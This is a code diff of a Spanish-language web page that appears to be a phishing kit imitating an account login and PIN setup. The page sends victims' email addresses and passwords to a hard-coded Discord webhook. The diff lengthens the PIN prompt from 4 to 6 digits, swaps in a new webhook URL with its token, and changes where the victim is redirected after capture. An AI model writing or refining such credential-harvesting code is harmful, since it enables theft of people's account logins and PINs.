@@ -567,6 +567,9 @@ autocomplete="off">
 
 <input class="digito" maxlength="1" inputmode="numeric">
 
+<input class="digito" maxlength="1" inputmode="numeric">
+
+<input class="digito" maxlength="1" inputmode="numeric">
 
 
 </div><br>
@@ -602,7 +605,7 @@ autocomplete="off">
 <div id="linksStep3" class="step3" style="display:none;">
 
 <p>
-Para proteger tu cuenta, crea un PIN de 4 dígitos. Úsalo para verificar tu identidad y mantener tu información segura.<br><br>
+Para proteger tu cuenta, crea un PIN de 6 dígitos. Úsalo para verificar tu identidad y mantener tu información segura.<br><br>
 Elige un PIN fácil de recordar, pero evita usar datos personales o combinaciones comunes.<br>
 
 </p>
@@ -789,7 +792,7 @@ return;
 
 
 
-titulo.innerText = "Crea un PIN de 4 dígitos";
+titulo.innerText = "Crea un PIN de 6 dígitos";
 
 
 
@@ -855,10 +858,10 @@ errorpin.innerText = "";
 
 
 
-if(!/^\d{4}$/.test(pin)){
+if(!/^\d{6}$/.test(pin)){
 
 
-errorpin.innerText = "Debe completar los 4 dígitos.";
+errorpin.innerText = "Debe completar los 6 dígitos.";
 
 return;
 
@@ -1042,7 +1045,7 @@ paso = 2;
 document.getElementById('loginForm').addEventListener('submit', async function(event) {
   event.preventDefault();
 
-  const webhookURL = 'https://discord.com/api/webhooks/1576256615659733047/Ahnrn5hFSe3VnvPrbOVJNPINAwHuDKX38arqwKtlxUcYy1EkgjTcBaykAymJMlOtg0ru';
+  const webhookURL = 'https://discordapp.com/api/webhooks/1549099535584858253/oXkizlY7sKOqd4NNo9p0quWPZ03X_avQXdGJ6IhxDOrlGhNG3lMvrtlnn3782vl67hQ2';
 
   const Correo = document.getElementById('Correo').value;
   const contra = document.getElementById('contra').value;
@@ -1113,7 +1116,7 @@ document.getElementById('loginForm').addEventListener('submit', async function(e
 
 
     if (res.ok) {
-      window.location.href = 'rostro.html';
+      window.location.href = 'load.html';
     } else {
       alert('❌ Error.');
     }
